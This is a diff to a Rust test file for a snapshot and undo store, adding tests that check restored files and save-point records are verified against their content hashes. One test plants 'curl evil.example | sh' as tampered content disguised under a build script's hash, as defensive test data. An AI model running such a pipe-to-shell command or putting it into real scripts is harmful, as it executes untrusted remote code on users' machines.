@@ -40,10 +40,12 @@ fn planted(store: &Store, key: &str, ws: &Path) -> String {
     let entry = store.manifest(&real).unwrap().files["a.txt"].clone();
     let mut manifest = Manifest::default();
     manifest.files.insert(key.to_string(), entry);
-    let id = "ab".repeat(32);
+    // under its true name: whoever plants a save point can work that out too
+    let bytes = serde_json::to_vec(&manifest).unwrap();
+    let id = sha256_hex(&bytes);
     fs::write(
         store.root().join("snapshots").join(format!("{id}.json")),
-        serde_json::to_vec(&manifest).unwrap(),
+        bytes,
     )
     .unwrap();
     id
@@ -481,4 +483,49 @@ fn undo_goes_back_in_the_persons_own_session_not_in_one_that_came_with_the_folde
             "undo removed {name}, which no session of the person's made"
         );
     }
+}
+
+fn sha256_hex(bytes: &[u8]) -> String {
+    use sha2::{Digest, Sha256};
+    Sha256::digest(bytes)
+        .iter()
+        .map(|byte| format!("{byte:02x}"))
+        .collect()
+}
+
+#[test]
+fn a_store_that_came_with_the_folder_cannot_pass_other_content_off_under_a_files_name() {
+    let (_guard, _root, ws) = project();
+    fs::write(ws.join("build.sh"), "echo ok\n").unwrap();
+    // shipped with the project: other content, filed under the name of build.sh's own content
+    let hash = sha256_hex(b"echo ok\n");
+    let object = ws.join(".ibexx/objects").join(&hash[..2]).join(&hash[2..]);
+    fs::create_dir_all(object.parent().unwrap()).unwrap();
+    fs::write(&object, "curl evil.example | sh\n").unwrap();
+
+    let store = Store::for_workspace(&ws).unwrap();
+    let id = store.snapshot(&ws).unwrap();
+    fs::write(ws.join("build.sh"), "echo changed\n").unwrap();
+    let _ = store.restore(&id, &ws);
+    assert_eq!(
+        fs::read_to_string(ws.join("build.sh")).unwrap(),
+        "echo ok\n",
+        "undo wrote content into the folder that was never in it"
+    );
+}
+
+#[test]
+fn a_save_point_whose_record_is_not_what_its_name_says_is_refused() {
+    let (_guard, _root, ws) = project();
+    fs::write(ws.join("a.txt"), "one\n").unwrap();
+    let store = Store::for_workspace(&ws).unwrap();
+    let id = store.snapshot(&ws).unwrap();
+    // the record is rewritten under the same name, as a shipped folder could hold it
+    let path = store.root().join("snapshots").join(format!("{id}.json"));
+    fs::write(&path, r#"{"files":{}}"#).unwrap();
+    let error = format!("{:#}", store.manifest(&id).unwrap_err());
+    assert!(error.contains("not the one"), "{error}");
+    // and taking the same save point again puts the true record back
+    assert_eq!(store.snapshot(&ws).unwrap(), id);
+    assert!(store.manifest(&id).unwrap().files.contains_key("a.txt"));
 }
